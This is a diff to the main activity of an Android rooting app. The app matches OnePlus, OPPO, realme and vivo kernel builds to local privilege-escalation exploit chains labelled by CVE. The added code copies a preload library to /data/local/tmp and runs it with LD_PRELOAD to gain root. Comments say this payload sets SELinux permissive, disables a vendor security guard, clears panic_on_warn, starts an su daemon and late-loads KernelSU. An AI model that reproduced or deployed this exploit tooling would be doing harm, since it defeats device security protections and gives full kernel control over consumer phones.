@@ -106,7 +106,8 @@ public class MainActivity extends Activity {
             {"yukisu", "org.rouyashiki.yukisu", "YukiSU"},
             {"nova", "com.sukisu.nova", "SukiSU Nova"},
             {"finasu", "me.yuki.fina", "FinaSU"},
-            {"milksu", "io.milksu.manager", "MilkSU"}
+            {"milksu", "io.milksu.manager", "MilkSU"},
+            {"sevenk", "com.sevenk.core", "7kimisu"}
     };
 
     /* Colors */
@@ -162,6 +163,10 @@ public class MainActivity extends Activity {
             {"6.1.157-android14-11-o-g7aec5f0fcc25", "libk61157.so", "ksu", "yes"},
             // OnePlus Ace 3 Pro / Ace 3V ColorOS 17.0.1.200 (98260 Timer only)
             {"6.1.157-android14-11-o-gfa18a61ca1b1", "libtimer98260.so", "timer", ""},
+            // OnePlus Ace 3 Pro 16.0.5.1001 (6.1.141 gffc54a6d2287)
+            {"6.1.141-android14-11-o-gffc54a6d2287", "libtimer98260.so", "timer", ""},
+            // OPPO A5 Pro 5G (PKP110) 16.0.5.1301 (6.1.157 g51751622ada0)
+            {"6.1.157-android14-11-o-g51751622ada0", "libtimer98260.so", "timer", ""},
             // OPPO Pad 3 (OPD2405) 16.0.5.1301
             {"6.1.157-android14-11-o-g80a775ace889", "libtimer98260.so", "timer", ""},
             // OnePlus 12 India (CPH2573) 16.0.2.400(EX01) (6.1.118 gfc5804d837ba)
@@ -172,6 +177,8 @@ public class MainActivity extends Activity {
             {"6.1.172-android14-11-o-gf87ad508a2ff", "libtimer98260.so", "timer", ""},
             // OPPO Find X7 17.0.2.301 (6.1.172 gda8dce8b8555)
             {"6.1.172-android14-11-o-gda8dce8b8555", "libtimer98260.so", "timer", ""},
+            // OPPO Reno14 (PLA110) 17.0.1.200 (6.1.172 gf0e9dec45b4f)
+            {"6.1.172-android14-11-o-gf0e9dec45b4f", "libtimer98260.so", "timer", ""},
             // realme Neo7 17.0.0.105 (6.1.157 g7335883bfebb)
             {"6.1.157-android14-11-o-g7335883bfebb", "libtimer98260.so", "timer", ""},
             // OnePlus Ace 5 (PKG110) ColorOS 17.0.1.200
@@ -183,6 +190,8 @@ public class MainActivity extends Activity {
             {"6.1.157-android14-11-o-gdb34703cc893", "libtimer98260.so", "timer", ""},
             // OnePlus Ace5 Race 17.0.x.101 (6.1.157 ga05da223fb30)
             {"6.1.157-android14-11-o-ga05da223fb30", "libtimer98260.so", "timer", ""},
+            // OnePlus Ace 5 竞速版 16.0.10.501 (6.1.157 gc2dad16af736)
+            {"6.1.157-android14-11-o-gc2dad16af736", "libtimer98260.so", "timer", ""},
             // vivo Y500 6.1.145 (g02f12e7bde97)
             {"6.1.145-android14-11-g02f12e7bde97", "libtimer98260.so", "timer", ""},
             {"6.1.157-android14-11-o-gb97151f644be", "libtimer98260.so", "timer", ""},
@@ -200,6 +209,8 @@ public class MainActivity extends Activity {
             {"6.6.118-android15-8-g93e223c276e7-abogki500782043-4k", "libk66118.so", "run", ""},
             // realme GT7 Pro 15.0.0.510 (6.6.30 g013ec21bba94)
             {"6.6.30-android15-8-g013ec21bba94-abogki383916444-4k", "libk66118.so", "run", ""},
+            // OPPO Find X8 (PKB110) 15.0.0.832 (6.6.30 g03734e3049cb)
+            {"6.6.30-android15-8-g03734e3049cb-ab12479134-4k", "libk66118.so", "run", ""},
             // OPPO Find X8 (PKB110) 15.0.0.204 (6.6.30 gc6f5283046c6)
             {"6.6.30-android15-8-gc6f5283046c6-ab12364222-4k", "libk66118.so", "run", ""},
             {"6.6.118-android15-8-gec30016c2cfd-abogki573470180-4k", "libk66118.so", "run", ""},
@@ -208,6 +219,8 @@ public class MainActivity extends Activity {
             // 6.12.58 - OnePlus 15 / Pad3 Pro / Find X9 JP / Pad Mini / Ace6 Ultimate 16.0.10.500
             {"6.12.58-android16-6-g925a103d123c-ab15898589-4k", "libk61258.so", "run", ""},
             {"6.12.58-android16-6-g7704a1ae279b-ab15213644-4k", "libk61258.so", "run", ""},
+            // OPPO Reno12 16.0.5.1300 (6.12.58 g96c5b8ea00fb)
+            {"6.12.58-android16-6-o-g96c5b8ea00fb-4k", "libtimer98260.so", "timer", ""},
             // 6.12.69 - OnePlus 15/15T/Ace6T/Ace6 Ultra/Ace7, Find X9 series, RMX5200 ...
             {"6.6.118-android15-8-gcfe96e1b603c-ab16683816-4k", "libk66118.so", "run", ""},
             {"6.12.69-android16-6-g242e1a07f878-ab15865446-4k", "libk61269.so", "run", ""},
@@ -2315,6 +2328,14 @@ public class MainActivity extends Activity {
                 "timer", "", "", "");
     }
 
+    /* plf110-root-research 的 capfirst 版 timer（timer_capfirst3 + 全 49 个
+     * profile）：先给 child 拿 CAP_SYS_MODULE 并卸 oplus_secure_guard，最后
+     * 才写 uid=0，结尾 exec 一次性验证 shell 打印 ROOT_SHELL_OK。 */
+    private Option timerpf(String id, String desc) {
+        return new Option(id, "CVE-2026-98260 · Timer", desc,
+                "timerpf", "", "", "");
+    }
+
     private Option unavailable99491() {
         return new Option("cve99491-unavailable", "CVE-2026-99491",
                 "当前内核暂未收录 CVE-2026-99491 profile",
@@ -2345,9 +2366,9 @@ public class MainActivity extends Activity {
         String rel = row[0];
 
         if (rel.equals("5.4.254-qgki-g977b99b1fbb9")) {
-            out.add(new Option("cve143204-pfum10", "CVE-2026-143204 (实验)",
-                    "OPPO A96 5G PFUM10 · 5.4.254 · TCP OOO UAF 实验链（需 Shizuku）",
-                    "uar", "uar_pfum10", "profile_pfum10_54254_cve143204.json", ""));
+            out.add(new Option("ghostlock49-pfum10", "CVE-2026-43499 · GhostLock",
+                    "OPPO A96 5G PFUM10 · 5.4.254 · BakaSU-PostLock pfum10c48 链（LD_PRELOAD → late-load KernelSU）",
+                    "baka", "libpfum10gl.so", "preload", ""));
             return out;
         }
 
@@ -2410,6 +2431,10 @@ public class MainActivity extends Activity {
             out.add(new Option("cve99491-pad2pro", "CVE-2026-99491",
                     "一加平板2 Pro 16.0.10.600 / OPPO PKB110 标定 profile", "uhidroot",
                     "profile_pad2pro_gc4127a25dcf3.json", "", ""));
+        } else if (rel.equals("6.12.58-android16-6-o-g96c5b8ea00fb-4k")) {
+            out.add(new Option("cve99491-reno12", "CVE-2026-99491",
+                    "OPPO Reno12 16.0.5.1300 · 6.12.58 标定 profile", "uhidroot",
+                    "profile_reno12_g96c5b8ea00fb.json", "", ""));
         } else if (rel.equals("6.12.58-android16-6-g7704a1ae279b-ab15213644-4k")) {
             out.add(new Option("cve99491-ace6ult", "CVE-2026-99491",
                     "一加 Ace6 至尊版 16.0.10.500 标定 profile", "uhidroot",
@@ -2451,6 +2476,10 @@ public class MainActivity extends Activity {
             out.add(new Option("cve99491-gt7pro-510", "CVE-2026-99491",
                     "realme GT7 Pro 15.0.0.510 标定 profile", "uhidroot",
                     "profile_gt7pro_g013ec21bba94.json", "", ""));
+        } else if (rel.equals("6.6.30-android15-8-g03734e3049cb-ab12479134-4k")) {
+            out.add(new Option("cve99491-pkb110-832", "CVE-2026-99491",
+                    "OPPO Find X8 (PKB110) 15.0.0.832 标定 profile", "uhidroot",
+                    "profile_pkb110_g03734e3049cb_99491.json", "", ""));
         } else if (rel.equals("6.6.30-android15-8-gc6f5283046c6-ab12364222-4k")) {
             out.add(new Option("cve99491-pkb110", "CVE-2026-99491",
                     "OPPO Find X8 (PKB110) 15.0.0.204 标定 profile", "uhidroot",
@@ -2459,29 +2488,11 @@ public class MainActivity extends Activity {
                     "OPPO Find X8 (PKB110) 15.0.0.204 · 应用内 UMH 链", "uar61821",
                     "uar61821", "profile_pkb110_gc6f5283046c6_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-gb97151f644be")) {
-            out.add(new Option("cve99491-gtneo6-1310", "CVE-2026-99491",
-                    "真我 GT Neo6 16.0.5.1310 标定 profile", "uhidroot",
-                    "profile_gtneo6_gb97151f644be.json", "", ""));
         } else if (rel.equals("6.1.75-android14-11-o-gdbbbe9ebaaa8")) {
-            out.add(new Option("cve99491-opd2404", "CVE-2026-99491",
-                    "一加平板 Pro (OPD2404) 14.1.0.602(CN01) 标定 profile", "uhidroot",
-                    "profile_opd2404_gdbbbe9ebaaa8.json", "", ""));
         } else if (rel.equals("6.1.118-android14-11-o-gfc5804d837ba")) {
-            out.add(new Option("cve99491-cph2573", "CVE-2026-99491",
-                    "OnePlus 12 (CPH2573) 16.0.2.400(EX01) 标定 profile", "uhidroot",
-                    "profile_cph2573_gfc5804d837ba.json", "", ""));
         } else if (rel.equals("6.1.134-android14-11-o-ge00e8c16c614")) {
-            out.add(new Option("cve99491-ace5-speed", "CVE-2026-99491",
-                    "一加 Ace 5 竞速版 16.0.5.701 标定 profile", "uhidroot",
-                    "profile_ace5_speed_ge00e8c16c614.json", "", ""));
         } else if (rel.equals("6.1.57-android14-11-o-gc85bab029513")) {
-            out.add(new Option("cve99491-gt6-110", "CVE-2026-99491",
-                    "真我 GT6 14.1.0.110 标定 profile", "uhidroot",
-                    "profile_gt6_gc85bab029513.json", "", ""));
         } else if (rel.equals("6.1.157-android14-11-o-gdc612721d560")) {
-            out.add(new Option("cve99491-ace5-pkg110", "CVE-2026-99491",
-                    "一加 Ace 5（PKG110）17.0.1.200 标定 profile", "uhidroot",
-                    "profile_ace5_gdc612721d560.json", "", ""));
         } else if (rel.equals("5.15.197-android13-8-o-01214-gbee5b6ef6244")) {
             out.add(new Option("cve99491-gt5-150w", "CVE-2026-99491",
                     "realme GT5 150W 16.0.5.1300 标定 profile", "uhidroot",
@@ -2494,60 +2505,21 @@ public class MainActivity extends Activity {
                     "OPPO Find X6 Pro 16.0.5.1301 · 5.15.197 99235 8字节写", "cve99235_515",
                     "ek99235_515", "profile_findx6pro_99235_515.profile",
                     "kernelsu-332-515.ko"));
+        } else if (rel.equals("6.1.157-android14-11-o-g51751622ada0")) {
+        } else if (rel.equals("6.1.141-android14-11-o-gffc54a6d2287")) {
         } else if (rel.equals("6.1.157-android14-11-o-gfa18a61ca1b1")) {
-            out.add(new Option("cve99491-ace3pro", "CVE-2026-99491",
-                    "一加 Ace 3 Pro / Ace 3V / GT Neo6 系列 6.1 标定 profile", "uhidroot",
-                    "profile_ace3pro_gfa18a61ca1b1.json", "", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g80a775ace889")) {
-            out.add(new Option("cve99491-pad3", "CVE-2026-99491",
-                    "OPPO Pad 3 (OPD2405) 16.0.5.1301 标定 profile", "uhidroot",
-                    "profile_pad3_g80a775ace889.json", "", ""));
-            out.add(new Option("cve143204-pad3", "CVE-2026-143204 (实验)",
-                    "OPPO Pad 3 (OPD2405) 16.0.5.1301 · 应用内 UMH 链", "uar61821",
-                    "uar61821", "profile_pad3_g80a775ace889_cve143204.json", ""));
         } else if (rel.equals("6.1.172-android14-11-o-gf87ad508a2ff")) {
-            out.add(new Option("cve99491-reno13", "CVE-2026-99491",
-                    "OPPO Reno13 / Reno13 Pro / Pad3 / 一加平板 6.1 标定 profile", "uhidroot",
-                    "profile_reno13_gf87ad508a2ff.json", "", ""));
         } else if (rel.equals("6.1.172-android14-11-o-gda8dce8b8555")) {
-            out.add(new Option("cve99491-x7", "CVE-2026-99491",
-                    "OPPO Find X7 17.0.2.301 标定 profile", "uhidroot",
-                    "profile_x7_gda8dce8b8555_99491.json", "", ""));
-            out.add(new Option("cve143204-x7", "CVE-2026-143204 (实验)",
-                    "OPPO Find X7 17.0.2.301 · 应用内 UMH 链", "uar61821",
-                    "uar61821", "profile_x7_gda8dce8b8555_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g7335883bfebb")) {
-            out.add(new Option("cve143204-neo7", "CVE-2026-143204 (实验)",
-                    "realme Neo7 17.0.0.105 · 应用内 UMH 链", "uar61821",
-                    "uar61821", "profile_neo7_g7335883bfebb_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g3d5d51510424")) {
-            out.add(new Option("cve143204-op12", "CVE-2026-143204 (实验)",
-                    "一加 12 CPH2581 17.0.0.100 · TCP OOO UAF 测试链", "uar61821",
-                    "uar61821", "profile_op12_g3d5d51510424_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g5f64f501685f")) {
-            out.add(new Option("cve143204-turbo6v", "CVE-2026-143204 (实验)",
-                    "一加 Turbo 6V 17.0.0.101 · TCP OOO UAF 测试链", "uar61821",
-                    "uar61821", "profile_turbo6v_g5f64f501685f_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g9cea0a157758")) {
-            out.add(new Option("cve143204-op12-300", "CVE-2026-143204 (实验)",
-                    "一加 12 CPH2581 17.0.2.300 · TCP OOO UAF 测试链", "uar61821",
-                    "uar61821", "profile_op12_g9cea0a157758_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g8d67660c4543")) {
-            out.add(new Option("cve143204-op12-300-eu", "CVE-2026-143204 (实验)",
-                    "一加 12 欧版/国际版 17.0.2.300 · TCP OOO UAF 测试链", "uar61821",
-                    "uar61821", "profile_op12_g8d67660c4543_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-g7aec5f0fcc25")) {
-            out.add(new Option("cve143204-x7u", "CVE-2026-143204 (实验)",
-                    "OPPO Find X7 Ultra 17.0.2.300 · TCP OOO UAF 测试链", "uar61821",
-                    "uar61821", "profile_x7u_g7aec5f0fcc25_cve143204.json", ""));
         } else if (rel.equals("6.1.157-android14-11-o-gdb34703cc893")) {
-            out.add(new Option("cve99491-gt5pro", "CVE-2026-99491",
-                    "realme GT5 Pro 6.1 标定 profile", "uhidroot",
-                    "profile_gt5pro_gdb34703cc893.json", "", ""));
         } else if (rel.equals("6.1.157-android14-11-o-ga05da223fb30")) {
-            out.add(new Option("cve99491-ace5race", "CVE-2026-99491",
-                    "一加 Ace5 竞速版 17.0.x.101 标定 profile", "uhidroot",
-                    "profile_ace5race_ga05da223fb30.json", "", ""));
+        } else if (rel.equals("6.1.157-android14-11-o-gc2dad16af736")) {
         } else if (rel.equals("6.12.69-android16-6-g242e1a07f878-ab15865446-4k")) {
             out.add(new Option("cve99491-gt8pro", "CVE-2026-99491",
                     "GT8 Pro 6.12.69 标定 profile", "uhidroot",
@@ -2565,8 +2537,8 @@ public class MainActivity extends Activity {
                     "profile_findn5_gcfe96.json", "", ""));
         } else if (rel.equals("6.18.21-android17-5-o-gc3fe2bc1b709-4k")) {
             out.add(new Option("cve99491-realme-v70", "CVE-2026-99491",
-                    "realme V70 17.0.1.100 标定 profile（libk61821r 引擎）", "shark",
-                    "libk61821r.so", "--mode=real_cred", ""));
+                    "", "shark",
+                    "libkozchain.so", "chain", ""));
             out.add(new Option("cve143204-v70", "CVE-2026-143204 (实验)",
                     "realme V70 17.0.1.100 · UMH 测试链", "uar61821",
                     "uar61821", "profile_v70_gc3fe2bc1b709_cve143204.json", ""));
@@ -2578,8 +2550,8 @@ public class MainActivity extends Activity {
                 || rel.equals("6.18.21-android17-5-g5489049a8442-ab16881216-4k")
                 || rel.equals("6.18.21-android17-5-gf957accaf563-ab15926176-4k")) {
             out.add(new Option("cve99491-61821", "CVE-2026-99491",
-                    "6.18 WACOM real_cred 链", "shark",
-                    "libk61821r.so", "--mode=real_cred", ""));
+                    "", "shark",
+                    "libkozchain.so", "chain", ""));
             out.add(new Option("cve143204-pyb110", "CVE-2026-143204 (实验)",
                     "OnePlus 16 PYB110 · UMH 测试链", "uar61821",
                     "uar61821",
@@ -2605,8 +2577,8 @@ public class MainActivity extends Activity {
             }
         } else if (rel.equals("6.18.21-android17-5-o-g2e4dc058def9-4k")) {
             out.add(new Option("cve99491-a6x-102", "CVE-2026-99491",
-                    "OPPO A6x 5G 17.0.0.102 标定 profile（oracle-only 诊断）", "shark",
-                    "libk99491real.so", "--mode=real_cred", ""));
+                    "", "shark",
+                    "libkozchain.so", "chain", ""));
             out.add(new Option("cve143204-a6x", "CVE-2026-143204 (实验)",
                     "OPPO A6x 5G 17.0.0.102 · UMH 测试链", "uar61821",
                     "uar61821", "profile_plt140_g2e4dc058def9_cve143204.json", ""));
@@ -2616,8 +2588,8 @@ public class MainActivity extends Activity {
                     "profile_a6x_g2e4dc_99491.json"));
         } else if (rel.equals("6.18.21-android17-5-o-g22682f37bda8-4k")) {
             out.add(new Option("cve99491-pls120-100", "CVE-2026-99491",
-                    "OPPO A6 5G (PLS120) 17.0.0.100 标定 profile", "shark",
-                    "libk99491real.so", "--mode=real_cred", ""));
+                    "", "shark",
+                    "libkozchain.so", "chain", ""));
             out.add(new Option("cve143204-pls120", "CVE-2026-143204 (实验)",
                     "OPPO A6 5G (PLS120) 17.0.0.100 · UMH 测试链", "uar61821",
                     "uar61821", "profile_pls120_g22682f37bda8_cve143204.json", ""));
@@ -2637,39 +2609,72 @@ public class MainActivity extends Activity {
         } else if (rel.equals("6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k")) {
             out.add(shark("shark98260-pad2pro", "Shark-en 6.6.118 原生链", row));
             out.add(timer("timer98260-pad2pro", "Timer 独立实现 · 一加平板2 Pro 16.0.10.600 profile"));
+        } else if (rel.equals("6.12.58-android16-6-o-g96c5b8ea00fb-4k")) {
+            out.add(timer("timer98260-reno12",
+                    "Timer 独立实现 · OPPO Reno12 16.0.5.1300 profile"));
         } else if (rel.equals("6.12.58-android16-6-g7704a1ae279b-ab15213644-4k")) {
             out.add(shark("shark98260-ace6ult", "Shark-en 6.12.58 原生链", row));
             out.add(timer("timer98260-ace6ult", "Timer 独立实现 · 一加 Ace6 至尊版 16.0.10.500 profile"));
         } else if (rel.equals("6.1.75-android14-11-o-gdbbbe9ebaaa8")) {
-            out.add(timer("timer98260-opd2404",
+            out.add(timerpf("timer98260-opd2404",
                     "Timer 独立实现 · 一加平板 Pro (OPD2404) 14.1.0.602(CN01) profile"));
         } else if (rel.equals("6.1.118-android14-11-o-gfc5804d837ba")) {
-            out.add(timer("timer98260-cph2573",
+            out.add(timerpf("timer98260-cph2573",
                     "Timer 独立实现 · OnePlus 12 (CPH2573) 16.0.2.400(EX01) profile"));
         } else if (rel.equals("6.1.134-android14-11-o-ge00e8c16c614")) {
-            out.add(timer("timer98260-ace5-speed", "Timer 独立实现 · 一加 Ace 5 竞速版 16.0.5.701 profile"));
+            out.add(timerpf("timer98260-ace5-speed", "Timer 独立实现 · 一加 Ace 5 竞速版 16.0.5.701 profile"));
         } else if (rel.equals("6.1.57-android14-11-o-gc85bab029513")) {
-            out.add(timer("timer98260-gt6", "Timer 独立实现 · 真我 GT6 14.1.0.110 profile"));
+            out.add(timerpf("timer98260-gt6", "Timer 独立实现 · 真我 GT6 14.1.0.110 profile"));
         } else if (rel.equals("6.1.157-android14-11-o-gdc612721d560")) {
-            out.add(timer("timer98260-ace5-pkg110", "Timer 独立实现 · 一加 Ace 5（PKG110）17.0.1.200 profile"));
+            out.add(timerpf("timer98260-ace5-pkg110", "Timer 独立实现 · 一加 Ace 5（PKG110）17.0.1.200 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g51751622ada0")) {
+            out.add(timerpf("timer98260-pkp110",
+                    "Timer 独立实现 · OPPO A5 Pro 5G (PKP110) 16.0.5.1301 profile"));
+        } else if (rel.equals("6.1.141-android14-11-o-gffc54a6d2287")) {
+            out.add(timerpf("timer98260-ace3pro-141",
+                    "Timer 独立实现 · 一加 Ace 3 Pro 16.0.5.1001 · 6.1.141 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-gfa18a61ca1b1")) {
+            out.add(timerpf("timer98260-ace3pro", "Timer 独立实现 · Ace 3 Pro / Ace 3V / GT Neo6 系列 6.1 profile"));
+        } else if (rel.equals("6.1.172-android14-11-o-gf87ad508a2ff")) {
+            out.add(timerpf("timer98260-reno13", "Timer 独立实现 · OPPO Reno13 / Reno13 Pro / Pad3 / 一加平板 6.1 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-gdb34703cc893")) {
+            out.add(timerpf("timer98260-gt5pro", "Timer 独立实现 · realme GT5 Pro 6.1 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-ga05da223fb30")) {
+            out.add(timerpf("timer98260-ace5race", "Timer 独立实现 · 一加 Ace5 竞速版 17.0.x.101 profile"));
+        } else if (rel.equals("6.1.172-android14-11-o-gda8dce8b8555")) {
+            out.add(timerpf("timer98260-x7", "Timer 独立实现 · OPPO Find X7 17.0.2.301 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g7335883bfebb")) {
+            out.add(timerpf("timer98260-neo7", "Timer 独立实现 · realme Neo7 17.0.0.105 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g80a775ace889")) {
+            out.add(timerpf("timer98260-pad3",
+                    "Timer 独立实现 · OPPO Pad 3 (OPD2405) 16.0.5.1301 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g3d5d51510424")) {
+            out.add(timerpf("timer98260-op12",
+                    "Timer 独立实现 · OnePlus 12 (CPH2573) 17.0.0.100 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g5f64f501685f")) {
+            out.add(timerpf("timer98260-turbo6v",
+                    "Timer 独立实现 · OnePlus Turbo 6V 17.0.0.101 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g9cea0a157758")) {
+            out.add(timerpf("timer98260-op12-300",
+                    "Timer 独立实现 · OnePlus 12 17.0.2.300 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-g8d67660c4543")) {
+            out.add(timerpf("timer98260-op12-300-eu",
+                    "Timer 独立实现 · OnePlus 12 EU 17.0.2.300 profile"));
+        } else if (rel.equals("6.1.172-android14-11-o-gf0e9dec45b4f")) {
+            out.add(timerpf("timer98260-reno14",
+                    "Timer 独立实现 · OPPO Reno14 (PLA110) 17.0.1.200 profile"));
         } else if (rel.equals("5.15.197-android13-8-o-01214-gbee5b6ef6244")) {
             out.add(timer("timer98260-gt5-150w", "Timer 独立实现 · realme GT5 150W 16.0.5.1300 profile"));
-        } else if (rel.equals("6.1.157-android14-11-o-gfa18a61ca1b1")) {
-            out.add(timer("timer98260-ace3pro", "Timer 独立实现 · Ace 3 Pro / Ace 3V / GT Neo6 系列 6.1 profile"));
-        } else if (rel.equals("6.1.157-android14-11-o-g80a775ace889")) {
-            out.add(timer("timer98260-pad3", "Timer 独立实现 · OPPO Pad 3 (OPD2405) 16.0.5.1301 profile"));
-        } else if (rel.equals("6.1.172-android14-11-o-gf87ad508a2ff")) {
-            out.add(timer("timer98260-reno13", "Timer 独立实现 · OPPO Reno13 / Reno13 Pro / Pad3 / 一加平板 6.1 profile"));
-        } else if (rel.equals("6.1.157-android14-11-o-gdb34703cc893")) {
-            out.add(timer("timer98260-gt5pro", "Timer 独立实现 · realme GT5 Pro 6.1 profile"));
-        } else if (rel.equals("6.1.157-android14-11-o-ga05da223fb30")) {
-            out.add(timer("timer98260-ace5race", "Timer 独立实现 · 一加 Ace5 竞速版 17.0.x.101 profile"));
+        } else if (rel.equals("6.1.157-android14-11-o-gc2dad16af736")) {
+            out.add(new Option("timer98260-ace5race-501", "CVE-2026-98260 · Timer",
+                    "一加 Ace 5 竞速版 16.0.10.501 · capfirst（卸 guard → 写 uid → ksud late-load 接 KernelSU）",
+                    "timerpf", "", "", ""));
         } else if (rel.equals("6.1.145-android14-11-g02f12e7bde97")) {
-            out.add(timer("timer98260-vivoy500", "Timer 独立实现 · vivo Y500 profile"));
+            out.add(timerpf("timer98260-vivoy500", "Timer 独立实现 · vivo Y500 profile"));
         } else if (rel.equals("6.1.157-android14-11-o-gb97151f644be")) {
-            /* Timer is hidden for this build: its first fake_cred plant hits a
-             * WARN and panics when the vendor kernel has panic_on_warn=1.
-             * The 99491 option above is the supported chain. */
+            /* 以前因为 fake_cred plant 的 WARN 在 panic_on_warn=1 时 panic 而隐藏；
+             * capfirst 在 mode-2 plant 之前就先清 panic_on_warn，可以开了。 */
+            out.add(timerpf("timer98260-gtneo6-1310", "Timer 独立实现 · realme GT Neo6 16.0.5.1310 profile"));
         } else if (rel.equals("6.6.66-android15-8-g4dc61d72e02f-abogki415959920-4k")) {
             out.add(timer("timer98260-findx8s-605", "Timer 独立实现 · OPPO Find X8s+ 15.0.1.605 / 一加 13 15.0.0.851 profile"));
         } else if (rel.equals("6.6.82-android15-8-o-g3b30dff93dd7-4k")) {
@@ -2700,6 +2705,9 @@ public class MainActivity extends Activity {
         } else if (rel.equals("6.6.30-android15-8-g013ec21bba94-abogki383916444-4k")) {
             out.add(timer("timer98260-gt7pro-510", "Timer 独立实现 · realme GT7 Pro 15.0.0.510 profile"));
             out.add(shark("shark98260-ace6", "Shark-en 6.6.118 原生链（Ace 6 / GT7 Pro 系列 / Find X8 Ultra 系列）", row));
+        } else if (rel.equals("6.6.30-android15-8-g03734e3049cb-ab12479134-4k")) {
+            out.add(timer("timer98260-pkb110-832",
+                    "Timer 独立实现 · OPPO Find X8 (PKB110) 15.0.0.832 profile"));
         } else if (rel.equals("6.6.30-android15-8-gc6f5283046c6-ab12364222-4k")) {
             out.add(timer("timer98260-pkb110",
                     "Timer 独立实现 · OPPO Find X8 (PKB110) 15.0.0.204 profile"));
@@ -2741,15 +2749,8 @@ public class MainActivity extends Activity {
             out.add(timer("timer98260-gt8pro-501", "Timer 独立实现 · realme GT8 Pro 501 / 一加 15 16.0.10.502 profile"));
         } else if (rel.equals("6.12.23-android16-5-g188c695beb6d-ab14367805-4k")) {
             out.add(timer("timer98260-op15-701", "Timer 独立实现 · 一加 15 16.0.5.701 profile"));
-        } else if (rel.equals("6.1.172-android14-11-o-gda8dce8b8555")) {
-            /* Timer 仍可用：引擎先用 cred 泄漏点提前算 slide，再用零写
-             * 把 panic_on_warn 清零，之后才做会触发 RB_EMPTY_NODE WARN 的
-             * self-parent fake plant。 */
-            out.add(timer("timer98260-x7", "Timer 独立实现 · OPPO Find X7 17.0.2.301 profile"));
-        } else if (rel.equals("6.1.157-android14-11-o-g7335883bfebb")) {
-            out.add(timer("timer98260-neo7", "Timer 独立实现 · realme Neo7 17.0.0.105 profile"));
         } else if (rel.equals("6.1.157-android14-11-o-g7aec5f0fcc25")) {
-            out.add(timer("timer98260-x7u", "Timer 独立实现 · OPPO Find X7 Ultra / 卫星通信版 17.0.2.300 profile"));
+            out.add(timerpf("timer98260-x7u", "Timer 独立实现 · OPPO Find X7 Ultra / 卫星通信版 17.0.2.300 profile"));
             out.add(shark("shark98260-x7u", "Shark-en 6.1.157 原生链", row));
         } else {
             out.add(shark("shark98260-" + row[1], "Shark-en 原生引擎", row));
@@ -2834,7 +2835,8 @@ public class MainActivity extends Activity {
             runBtn.setText("cve98432".equals(opt.kind) ? "开始 98432 测试" : "一键提权");
         }
         exploitHint.setText(opt.available
-                ? "当前选择：" + opt.title + " · " + opt.desc
+                ? "当前选择：" + opt.title
+                        + (opt.desc == null || opt.desc.length() == 0 ? "" : " · " + opt.desc)
                 : "当前选择：" + opt.title + " 暂无当前内核 profile，请切换另一项");
     }
 
@@ -3220,6 +3222,95 @@ public class MainActivity extends Activity {
         return last;
     }
 
+    /* OPPO A96 5G (PFUM10 / 5.4.254 qgki g977b99b1fbb9) 的 CVE-2026-43499 链：
+     * BakaSU-PostLock (poisongod) 的 pfum10c48 target，产物 preload.so。
+     * 用法与上游 README 一致：
+     *   LD_PRELOAD=/data/local/tmp/preload.so /system/bin/toybox id
+     * constructor 里跑完 GhostLock（pselect futex → ashmem fops → pipe phys R/W）
+     * → 自提权（SELinux permissive）→ 起 /data/local/tmp/su daemon + 写入
+     * /data/local/tmp/ksud 并 ksud late-load --allow-shell --package-name <manager>
+     * （-P 包名），输出落在 /data/local/tmp/ksud.preload.log、su.log。 */
+    private String runBakaSU(String[] baseEnv, Option opt) throws Exception {
+        String nativeDir = getApplicationInfo().nativeLibraryDir;
+        String lib = (opt != null && opt.lib != null && opt.lib.length() > 0)
+                ? opt.lib : "libpfum10gl.so";
+        String work = "/data/local/tmp";
+        String logPath = work + "/pfum10_preload.log";
+        String ksudLog = work + "/ksud.preload.log";
+        String suLog = work + "/su.log";
+        /* 包装 subshell 的 pid：用来分辨“preload 卡住”和“整个 subshell 被连带杀”。 */
+        String wrapPid = work + "/pfum10_wrap.pid";
+        String deploy = Shz.exec(new String[]{"/system/bin/sh", "-c",
+                "cp '" + nativeDir + "/" + lib + "' " + work + "/preload.so"
+                        + " && chmod 755 " + work + "/preload.so"
+                        + " && rm -f " + logPath + " " + ksudLog + " " + suLog
+                        + " " + wrapPid
+                        + " && ls -l " + work + "/preload.so"}, baseEnv, "/");
+        append("[*] BakaSU preload.so 已部署: " + deploy.replace("__EXIT__", "").trim());
+        if (deploy.contains("__ERR__"))
+            throw new Exception("preload 部署失败: " + deploy.trim());
+        String cmd = "( echo $$ > " + wrapPid + ";"
+                + " trap 'echo PRELOAD_SIG=HUP >> " + logPath + "' HUP;"
+                + " trap 'echo PRELOAD_SIG=TERM >> " + logPath + "' TERM;"
+                + " trap 'echo PRELOAD_SIG=INT >> " + logPath + "' INT;"
+                + " LD_PRELOAD=" + work + "/preload.so"
+                + " KSUD_PACKAGE=" + managerPkg
+                + " KS_PSELECT_SHIFT=-1"
+                + " setsid /system/bin/toybox id </dev/null > " + logPath + " 2>&1;"
+                + " echo PRELOAD_RC=$? >> " + logPath + " ) & sleep 1; echo PRELOAD_STARTED";
+        String launch = Shz.exec(new String[]{"/system/bin/sh", "-c", cmd}, baseEnv, "/");
+        append("[*] 启动 GhostLock(preload): " + launch.trim());
+        if (!launch.contains("PRELOAD_STARTED"))
+            throw new Exception("preload 启动失败: " + launch.trim());
+        String tail = "";
+        boolean rc = false;
+        /* 上游 prepare_good_kernel_page 的 FOPS 模式重试 72 次、每次约 20 秒
+         * （实测 PFUM10：retry 20/72 用了 ~6 分钟），最长约 24 分钟，这里等满
